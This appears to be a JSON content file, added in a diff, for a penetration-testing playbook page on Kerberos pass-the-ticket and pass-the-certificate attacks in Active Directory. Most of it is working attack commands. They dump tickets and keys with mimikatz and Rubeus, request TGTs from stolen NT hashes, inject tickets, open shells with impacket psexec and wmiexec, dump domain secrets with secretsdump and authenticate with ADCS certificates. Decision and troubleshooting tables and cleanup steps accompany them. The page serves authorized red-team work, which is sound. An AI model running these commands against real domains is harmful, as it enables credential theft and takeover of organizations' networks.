@@ -1,0 +1,433 @@
+{
+ "slug": "pass-the-ticket",
+ "title": "Pass the Ticket & Pass the Certificate",
+ "navTitle": "",
+ "icon": "🎟️",
+ "sector": "ad",
+ "group": "ad",
+ "groupLabel": "Active Directory",
+ "kind": "ad",
+ "order": 50,
+ "reviewed": "2026-12-06",
+ "tags": [
+  "kerberos"
+ ],
+ "description": "a Kerberos ticket is a bearer credential. If you can obtain a TGT or a service ticket, you can present it without ever knowing the password. Pass-the-ticket is the Kerberos counterpart of pass-the-hash: dump tickets, request one from a hash or key, inject it into a logon session, and use the resulting access from Windows or Linux. The same idea extends to certificates, where a PFX replaces the ticket.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "pass-the-ticket-collect-tickets-and-keys",
+   "title": "Collect tickets and keys",
+   "rawTitle": "Collect tickets and keys",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "pass-the-ticket-01",
+     "n": "01",
+     "title": "Inventory what the host already holds",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "klist\nRubeus.exe triage\nRubeus.exe dump /nowrap\nmimikatz.exe\nprivilege::debug\nsekurlsa::tickets /export\nsekurlsa::ekeys\nexit"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a TGT for a privileged user, service tickets for CIFS/HTTP/LDAP, and AES256/RC4 keys in the `ekeys` output. `dump /nowrap` gives base64 you can paste without line breaks.",
+      "decision": "a privileged TGT exists → Step 03. Only your own tickets → request new ones from a hash or key (Step 02).",
+      "next": "Step 02 or 03.",
+      "mistake": "assuming a ticket in the cache belongs to the user you are running as. Check the principal with `klist`, not `whoami`.",
+      "evidence": "`klist` output, the ticket principal, and the exported `.kirbi` filenames."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "pass-the-ticket-02",
+     "n": "02",
+     "title": "Request a TGT from a hash or key",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-getTGT \"<DOMAIN>/<USERNAME>:<PASSWORD>\" -dc-ip <DOMAIN_CONTROLLER_IP>\nimpacket-getTGT -hashes \":<NTHASH>\" \"<DOMAIN>/<USERNAME>\" -dc-ip <DOMAIN_CONTROLLER_IP>\nexport KRB5CCNAME=\"$PWD/<USERNAME>.ccache\"\nklist"
+      },
+      {
+       "lang": "text",
+       "code": "Rubeus.exe asktgt /domain:<DOMAIN> /user:<USERNAME> /rc4:<NTHASH> /ptt\nRubeus.exe asktgt /domain:<DOMAIN> /user:<USERNAME> /aes256:<AES256_KEY> /ptt"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an NTLM hash, an AES256 key, or a password for the target account. Kerberos is time-sensitive; keep the host clock within five minutes of the DC.",
+      "lookFor": "a `.ccache` written on Linux or `PTT` success on Windows, and a TGT for the requested user.",
+      "decision": "the TGT is issued → Step 03 (Windows injection) or Step 04 (Linux use). `KDC_ERR_PREAUTH_FAILED` → the hash/key is wrong or the account requires a different etype.",
+      "next": "Step 03 or 04.",
+      "mistake": "using an NTLM hash as an AES key. `/rc4:` takes the NT hash, `/aes256:` takes the AES256 key; they are not interchangeable.",
+      "evidence": "the request command, the etype used, and the resulting ticket principal."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-inject-and-use",
+   "title": "Inject and use",
+   "rawTitle": "Inject and use",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "pass-the-ticket-03",
+     "n": "03",
+     "title": "Inject the ticket on Windows",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "Rubeus.exe ptt /ticket:[0;6c680]-2-0-40e10000-<USERNAME>@krbtgt-<DOMAIN>.kirbi\nRubeus.exe ptt /ticket:doIE1jCCBNKgAwIBBaEDAgEWooID...SNIP...\nmimikatz.exe \"kerberos::ptt C:\\tools\\ticket.kirbi\" \"exit\"\nklist\nRubeus.exe createnetonly /program:\"C:\\Windows\\System32\\cmd.exe\" /show"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an exported `.kirbi` ticket or a base64 blob, and local admin for some injection paths.",
+      "lookFor": "the ticket appearing in `klist` under the expected principal, and a new logon session when you use `createnetonly`.",
+      "decision": "the ticket is listed → Step 06 to use it. Injection fails → check the ticket is not expired and that you are not overwriting a more valuable session; use `createnetonly` to isolate.",
+      "next": "Step 06.",
+      "mistake": "injecting into your current session and losing your existing credentials. A sacrificial logon session keeps the two separate.",
+      "evidence": "`klist` before and after, the injection command, and the session id."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "pass-the-ticket-04",
+     "n": "04",
+     "title": "Convert and use the ticket from Linux",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-ticketConverter ticket.kirbi ticket.ccache\nexport KRB5CCNAME=\"$PWD/ticket.ccache\"\nklist\nimpacket-psexec -k -no-pass \"<DOMAIN>/<USERNAME>@<DC_HOSTNAME>.<DOMAIN>\"\nimpacket-wmiexec -k -no-pass \"<DOMAIN>/<USERNAME>@<DC_HOSTNAME>.<DOMAIN>\"\nnetexec smb <DC_HOSTNAME>.<DOMAIN> -k --use-kcache"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`klist` showing the ticket, and a shell or SMB session without a password prompt.",
+      "decision": "the tool accepts the cache → Step 06. `Server not found in Kerberos database` → the hostname does not match; use the FQDN and confirm DNS resolution.",
+      "next": "Step 06.",
+      "mistake": "using an IP address with Kerberos. Service tickets are issued for names; the target must be addressed by FQDN.",
+      "evidence": "the conversion, `klist`, and the authenticated command's output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "pass-the-ticket-05",
+     "n": "05",
+     "title": "Pass the certificate when the credential is a PFX",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "certipy req -u \"<USERNAME>@<DOMAIN>\" -p \"<PASSWORD>\" -ca \"<CA_NAME>\" -template \"<TEMPLATE>\" -target \"<DC_HOSTNAME>.<DOMAIN>\"\ncertipy auth -pfx <FILE>.pfx -dc-ip <DOMAIN_CONTROLLER_IP>\npython3 gettgtpkinit.py -cert-pfx <FILE>.pfx -dc-ip <DOMAIN_CONTROLLER_IP> \"<DOMAIN>/<USERNAME>\" <USERNAME>.ccache\nexport KRB5CCNAME=\"$PWD/<USERNAME>.ccache\""
+      },
+      {
+       "lang": "text",
+       "code": "Rubeus.exe asktgt /user:<USERNAME> /certificate:<FILE>.pfx /password:<PASSWORD> /ptt"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a certificate and key (PFX/PEM) for an account, usually from an ADCS template. `certipy` and PKINITtools are not installed here; install them first.",
+      "lookFor": "a TGT or an NT hash returned from the certificate, then normal Kerberos access.",
+      "decision": "the certificate authenticates → Step 06. `KDC_ERR_CLIENT_REVOKED` or `CERTIFICATE_MISMATCH` → the template or account is wrong; re-check the certificate's SAN and EKU.",
+      "next": "Step 06.",
+      "mistake": "treating the PFX password as the account password. The PFX password only protects the file; the certificate itself is the credential.",
+      "evidence": "the certificate's subject/SAN, the template, and the TGT or hash obtained."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-prove-access-and-clean-up",
+   "title": "Prove access and clean up",
+   "rawTitle": "Prove access and clean up",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "pass-the-ticket-06",
+     "n": "06",
+     "title": "Use the ticket and verify the access",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "dir \\\\<DC_HOSTNAME>.<DOMAIN>\\c$\nEnter-PSSession -ComputerName <DC_HOSTNAME>.<DOMAIN>\nwhoami\nhostname"
+      },
+      {
+       "lang": "bash",
+       "code": "netexec smb <DC_HOSTNAME>.<DOMAIN> -k --use-kcache --shares\nimpacket-secretsdump -k -no-pass \"<DOMAIN>/<USERNAME>@<DC_HOSTNAME>.<DOMAIN>\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the DC's administrative share, a remote PowerShell session, or secretsdump output — proof that the ticket, not the password, carried the access.",
+      "decision": "access works → record the principal and the proof. Access denied → the ticket is for the wrong service or has expired; go back to Step 02.",
+      "next": "Step 07.",
+      "mistake": "claiming Domain Admin from a ticket for a single service. Prove what the ticket actually reaches (CIFS, LDAP, WinRM) and report that.",
+      "evidence": "the command, `whoami`/`hostname`, and the resource reached."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "pass-the-ticket-07",
+     "n": "07",
+     "title": "Purge and record the chain",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "klist purge\nRubeus.exe purge"
+      },
+      {
+       "lang": "bash",
+       "code": "kdestroy -A 2>/dev/null\nrm -f ticket.ccache <USERNAME>.ccache ticket.kirbi\nls -la /tmp | grep -Ei \"ccache|kirbi\" || true"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "an empty ticket cache, removed `.kirbi`/`.ccache` files, and a note of how the ticket was obtained.",
+      "decision": "the engagement continues → keep the source hash or certificate path in the report, not the ticket itself. Finished → purge everything.",
+      "next": "reporting.",
+      "mistake": "leaving a privileged TGT in `/tmp`. It is a reusable credential and a finding in its own right.",
+      "evidence": "the purge commands, the ticket source, and the access it proved."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Privileged TGT in cache",
+       "Export and inject (Steps 01/03)",
+       "Assume it is yours"
+      ],
+      [
+       "Only an NTLM hash",
+       "`asktgt /rc4:` (Step 02)",
+       "Use it as `/aes256:`"
+      ],
+      [
+       "Only an AES256 key",
+       "`asktgt /aes256:` (Step 02)",
+       "Try `/rc4:`"
+      ],
+      [
+       "Kirbi on Linux",
+       "Convert to ccache (Step 04)",
+       "Point tools at the `.kirbi`"
+      ],
+      [
+       "PFX available",
+       "Certificate auth (Step 05)",
+       "Treat the PFX password as the account password"
+      ],
+      [
+       "Access denied after injection",
+       "Check service and expiry (Step 06)",
+       "Re-inject the same ticket"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`KRB_AP_ERR_SKEW`",
+       "Clock drift",
+       "Sync time within five minutes"
+      ],
+      [
+       "`Server not found in Kerberos database`",
+       "IP instead of FQDN",
+       "Use the host's FQDN and DNS"
+      ],
+      [
+       "`KDC_ERR_PREAUTH_FAILED`",
+       "Wrong hash/key/etype",
+       "Re-check the credential and `/rc4:` vs `/aes256:`"
+      ],
+      [
+       "Ticket injected but no access",
+       "Wrong service or expired",
+       "Inspect `klist`, request a fresh TGT"
+      ],
+      [
+       "Linux tool ignores the cache",
+       "`KRB5CCNAME` not exported",
+       "Export the absolute path"
+      ],
+      [
+       "`certipy` not found",
+       "Tool not installed",
+       "Install it and PKINITtools first"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`klist` before and after, with the ticket principal and expiry.",
+      "The source: hash, AES key, password, or certificate.",
+      "The injection or conversion command and the resulting cache.",
+      "The resource reached and the identity that reached it.",
+      "The purge commands and confirmation the cache is empty."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`klist(1)`, `kdestroy(1)`, `impacket-getTGT -h`.",
+      "Rubeus:",
+      "Mimikatz:",
+      "Certipy:",
+      "PKINITtools:",
+      "Impacket:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "pass-the-ticket-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `klist`, `impacket-getTGT`, `impacket-ticketConverter`, `impacket-psexec` and `netexec`. `Rubeus.exe`, `mimikatz`, `certipy` and PKINITtools are Windows or optional tools and are not installed here, so their steps name the binary and the package/source. No target was contacted, so every step is **Documented**. Ticket formats, clock skew and certificate templates are environment dependent; Steps 02–06 are **Advanced** and reuse a credential against the domain."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 11
+}
